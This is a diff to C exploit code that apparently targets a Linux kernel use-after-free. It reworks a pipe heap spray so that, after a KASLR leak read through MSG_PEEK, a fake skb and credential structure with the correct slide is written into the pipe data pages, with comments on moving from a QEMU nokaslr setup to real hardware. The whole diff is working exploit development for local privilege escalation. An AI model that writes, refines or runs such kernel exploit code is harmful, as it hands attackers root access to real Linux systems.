@@ -321,33 +321,46 @@ static int create_pipes_only(void)
 static int resize_and_fill_pipes(void)
 {
     unsigned resized = 0, filled = 0;
-    unsigned char *payload = malloc(LEAK_PIPE_FILL);
-    if (!payload)
-        return -1;
-    memset(payload, 'Q', LEAK_PIPE_FILL);
-    /* 在第一页 UAR_FAKE_PAGE_OFF 处预埋 fake skb+cred（land 路径 B）。
-     * QEMU 以 nokaslr 运行（slide=0）；真机需二段放置（leak 后再填）。 */
-    uar_build_fake_cred(payload + UAR_FAKE_PAGE_OFF, 0);
+    unsigned char one = 'Q';
+
     for (unsigned i = 0; i < g_pipes_made; i++) {
         if (fcntl(g_pipes[i][1], F_SETPIPE_SZ, LEAK_PIPE_SZ) != (int)LEAK_PIPE_SZ)
             continue;
         resized++;
     }
+    /* 第一阶段只写 1B：populate bufs[0]（page/offset/len/ops）并保留
+     * PIPE_BUF_FLAG_CAN_MERGE，使 leak 解除 KASLR 后能向同一数据页
+     * 追加写入 slide 正确的 fake skb+cred（见 fill_fake_cred_into_pipes）。 */
     for (unsigned i = 0; i < g_pipes_made; i++) {
-        size_t off = 0;
-        while (off < LEAK_PIPE_FILL) {
-            ssize_t n = write(g_pipes[i][1], payload + off, LEAK_PIPE_FILL - off);
-            if (n <= 0)
-                break;
-            off += (size_t)n;
-        }
-        if (off == LEAK_PIPE_FILL)
+        if (write(g_pipes[i][1], &one, 1) == 1)
             filled++;
     }
-    free(payload);
-    UAR_LOG("pipe spray: resized=%u filled=%u (bufs=%u x %zuB → kmalloc-2048)",
+    UAR_LOG("pipe spray: resized=%u buf0_ready=%u (1B/page, bufs=%u x %zuB → kmalloc-2048)",
             resized, filled, LEAK_PIPE_BUFS, (size_t)40);
     return filled ? 0 : -1;
+}
+
+/* 二段放置：leak 得到 slide 后，向每个 pipe 的数据页追加写入
+ * （offset 1.. 合并到已有 buf[0]，CAN_MERGE），在页内 UAR_FAKE_PAGE_OFF
+ * 处写入 slide 正确的 fake skb+cred。leak 拿到的 pipe_buffer[0].page
+ * 对应其中任一 pipe，全部 pipe 写入保证它也被覆盖。 */
+static int fill_fake_cred_into_pipes(uint64_t slide)
+{
+    enum { FAKE_TAIL = 256, TAIL_LEN = (int)UAR_FAKE_PAGE_OFF - 1 + FAKE_TAIL };
+    unsigned char tail[TAIL_LEN];
+    unsigned ok = 0;
+
+    memset(tail, 'Q', sizeof(tail));
+    uar_build_fake_cred(tail + (UAR_FAKE_PAGE_OFF - 1), slide);
+    for (unsigned i = 0; i < g_pipes_made; i++) {
+        if (g_pipes[i][1] < 0)
+            continue;
+        if (write(g_pipes[i][1], tail, sizeof(tail)) == (ssize_t)sizeof(tail))
+            ok++;
+    }
+    UAR_LOG("fake cred 二段写入: %u pipes (page+%#x, tail=%zuB, slide=%#llx)",
+            ok, UAR_FAKE_PAGE_OFF, sizeof(tail), (unsigned long long)slide);
+    return ok ? 0 : -1;
 }
 
 static void retire_pipes(void)
@@ -545,8 +558,13 @@ int uar_leak_kaslr(void)
         UAR_LOG("MSG_PEEK 扫描失败: %d", err);
         return -1;
     }
-    g_leak_pipes_alive = 1;
     g_kaslr_slide = candidate - UAR_SYM_ANON_PIPE_BUF_OPS;
+    if (fill_fake_cred_into_pipes(g_kaslr_slide) < 0) {
+        retire_pipes();
+        UAR_LOG("fake cred 二段写入失败");
+        return -1;
+    }
+    g_leak_pipes_alive = 1;
     g_state.kimage_text_base = UAR_IMAGE_BASE + g_kaslr_slide;
     g_state.sock_def_readable = candidate;
     g_state.stage = 2;
